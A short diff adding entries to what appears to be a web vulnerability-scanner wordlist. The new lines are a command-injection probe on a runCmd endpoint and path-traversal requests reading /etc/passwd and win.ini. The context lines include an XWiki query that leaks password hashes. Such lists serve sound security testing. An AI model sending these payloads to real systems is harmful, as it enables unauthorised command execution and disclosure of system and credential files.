@@ -973,3 +973,6 @@
 /solr/admin/configs?action=LIST&wt=json&omitHeader=true
 /xwiki/bin/get/XWiki/LiveTableResults?outputSyntax=plain&password_class=XWiki.XWikiUsers&collist=password&password=hash:SHA-512:c
 /bin/get/XWiki/LiveTableResults?outputSyntax=plain&password_class=XWiki.XWikiUsers&collist=password&password=hash:SHA-512:c
+/AdminPage/conf/runCmd?cmd=id
+/jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
+/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
